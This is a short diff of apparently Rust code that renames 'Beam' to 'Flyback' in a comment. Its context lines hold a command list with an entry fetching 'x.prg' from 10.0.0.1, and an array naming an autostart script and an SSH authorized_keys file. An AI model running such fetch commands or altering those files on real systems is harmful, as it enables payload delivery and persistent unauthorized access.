@@ -115,7 +115,7 @@ const ERRANDS: [&str; 11] = [
     "get -f http://10.0.0.1/x.prg",
 ];
 const MOST_SAID: u8 = 12;
-/// What Beam starts by itself, and who may come in.
+/// What Flyback starts by itself, and who may come in.
 const SHUT: [&str; 3] = ["/home/autoexec.sh", "/home/bin/x", "/system/ssh/authorized_keys"];
 
 fn errands() -> Vec<Vec<u8>> {
